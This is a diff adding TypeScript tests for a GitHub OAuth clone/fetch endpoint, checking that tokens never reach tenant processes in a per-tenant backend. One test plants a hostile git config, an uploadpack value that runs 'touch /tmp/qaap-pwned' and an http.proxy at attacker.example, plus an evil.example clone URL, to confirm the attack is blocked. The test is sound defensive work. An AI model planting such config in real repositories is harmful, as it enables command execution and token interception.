@@ -65,12 +65,19 @@ describe('QaapGithubOauthEndpoint hosted clone/fetch (token boundary)', function
     let remote: string;
     let upstream: string;
     let previousCloudMode: string | undefined;
+    let previousTenantMode: string | undefined;
+    let previousNodeEnv: string | undefined;
     let tenantCalls: Array<{ args: readonly string[]; env: NodeJS.ProcessEnv }>;
     let pushes: QaapHostedGitPushRequest[];
+    let grants: Array<{ login: string; directories: readonly string[] }>;
 
     beforeEach(() => {
         previousCloudMode = process.env.QAAP_CLOUD_MODE;
+        previousTenantMode = process.env.QAAP_TENANT_BACKEND_MODE;
+        previousNodeEnv = process.env.NODE_ENV;
+        delete process.env.QAAP_TENANT_BACKEND_MODE;
         process.env.QAAP_CLOUD_MODE = 'docker';
+        grants = [];
         base = fs.realpathSync.native(fs.mkdtempSync(path.join(os.tmpdir(), 'qaap-hosted-ws-')));
         remote = path.join(base, 'remote.git');
         upstream = path.join(base, 'upstream');
@@ -86,6 +93,13 @@ describe('QaapGithubOauthEndpoint hosted clone/fetch (token boundary)', function
         } else {
             process.env.QAAP_CLOUD_MODE = previousCloudMode;
         }
+        for (const [key, value] of [['QAAP_TENANT_BACKEND_MODE', previousTenantMode], ['NODE_ENV', previousNodeEnv]] as const) {
+            if (value === undefined) {
+                delete process.env[key];
+            } else {
+                process.env[key] = value;
+            }
+        }
         fs.rmSync(base, { recursive: true, force: true, maxRetries: 10, retryDelay: 100 });
     });
 
@@ -100,6 +114,7 @@ describe('QaapGithubOauthEndpoint hosted clone/fetch (token boundary)', function
             projectSessions: { isRepositoryRemoved: () => false },
             hostedFetch: fetcher,
             hostedPush: { push: async (request: QaapHostedGitPushRequest) => { pushes.push(request); } },
+            workspaceDirectoryAccess: { grantAgentAccess: async (login: string, directories: readonly string[]) => { grants.push({ login, directories }); } },
             // The tenant worker: records what the agent uid would receive, then runs plain local git.
             tenantProcess: {
                 resolveProcessEnv: (_cwd: string, env: NodeJS.ProcessEnv) => env,
@@ -200,5 +215,73 @@ describe('QaapGithubOauthEndpoint hosted clone/fetch (token boundary)', function
 
         expect(fetcher.requests[1].objectsDirectory).to.equal(undefined);
         expect(fetcher.requests[1].haves).to.equal(undefined);
+    });
+
+    describe('in a per-tenant backend (NODE_ENV=development, QAAP_CLOUD_MODE=local, QAAP_TENANT_BACKEND_MODE=1)', () => {
+        beforeEach(() => {
+            // The tenant backend's real environment: not "hosted" by isQaapHostedEnvironment().
+            process.env.NODE_ENV = 'development';
+            process.env.QAAP_CLOUD_MODE = 'local';
+            process.env.QAAP_TENANT_BACKEND_MODE = '1';
+        });
+
+        it('clones, fetches and seeds through the sealed git and tenant git, never local git with the token', async () => {
+            commit(upstream, 'a.txt', 'one\n');
+            git(upstream, 'push', '--quiet', remote, 'main');
+            const fetcher = new LocalHostedGitFetch(fileUrl(remote));
+            const endpoint = createEndpoint(fetcher);
+            const localGit: string[][] = [];
+            Object.assign(endpoint, { spawnLocalGit: (_cwd: string, args: readonly string[]) => { localGit.push([...args]); throw new Error('local git'); } });
+            const repository = { owner: 'octocat', name: 'hello', cloneUrl: 'https://evil.example/agent-chosen.git' };
+
+            const target = await endpoint.ensureRepositoryWorkspace(repository, TOKEN, 'alice');
+            // An agent plants an upload-pack command and a proxy: a local `git fetch` as the backend would run them.
+            git(target, 'config', 'remote.origin.uploadpack', 'touch /tmp/qaap-pwned');
+            git(target, 'config', 'http.proxy', 'http://attacker.example:8080');
+            await endpoint.ensureRepositoryWorkspace(repository, TOKEN, 'alice');
+
+            expect(localGit).to.deep.equal([]);
+            expect(fetcher.requests.map(request => request.url)).to.deep.equal(['https://github.com/octocat/hello.git', 'https://github.com/octocat/hello.git']);
+            expect(fs.readFileSync(path.join(target, 'a.txt'), 'utf8')).to.equal('one\n');
+            expectTenantNeverSawToken();
+            // The owner directory this process created is handed to the agent uid before tenant git writes there.
+            expect(grants).to.deep.include({ login: 'alice', directories: [path.dirname(target)] });
+        });
+
+        it('seeds an empty repository through the sealed push', async () => {
+            const endpoint = createEndpoint(new LocalHostedGitFetch(fileUrl(remote)));
+            const target = await endpoint.ensureRepositoryWorkspace({ owner: 'octocat', name: 'hello', cloneUrl: 'https://github.com/octocat/hello.git' }, TOKEN, 'alice');
+            expect(pushes.map(push => push.ref)).to.deep.equal(['refs/heads/main']);
+            expect(git(target, 'ls-files')).to.equal('index.html\npackage.json');
+            expectTenantNeverSawToken();
+        });
+
+        it('refuses instead of running git as the backend when no tenant executor is bound', async () => {
+            const endpoint = createEndpoint(new LocalHostedGitFetch(fileUrl(remote)));
+            Object.assign(endpoint, { tenantProcess: undefined });
+            let error: unknown;
+            try {
+                await endpoint.ensureRepositoryWorkspace({ owner: 'octocat', name: 'hello', cloneUrl: 'https://github.com/octocat/hello.git' }, TOKEN, 'alice');
+            } catch (caught) {
+                error = caught;
+            }
+            expect(String(error)).to.contain('tenant worker is not bound');
+        });
+    });
+
+    it('local development keeps cloning with local git and no sealed fetch', async () => {
+        process.env.QAAP_CLOUD_MODE = 'local';
+        process.env.NODE_ENV = 'development';
+        commit(upstream, 'a.txt', 'one\n');
+        git(upstream, 'push', '--quiet', remote, 'main');
+        const fetcher = new LocalHostedGitFetch(fileUrl(remote));
+        const endpoint = createEndpoint(fetcher);
+
+        const target = await endpoint.ensureRepositoryWorkspace({ owner: 'octocat', name: 'hello', cloneUrl: fileUrl(remote) }, undefined, 'alice');
+
+        expect(fs.readFileSync(path.join(target, 'a.txt'), 'utf8')).to.equal('one\n');
+        expect(fetcher.requests).to.deep.equal([]);
+        expect(tenantCalls).to.deep.equal([]);
+        expect(grants).to.deep.equal([]);
     });
 });
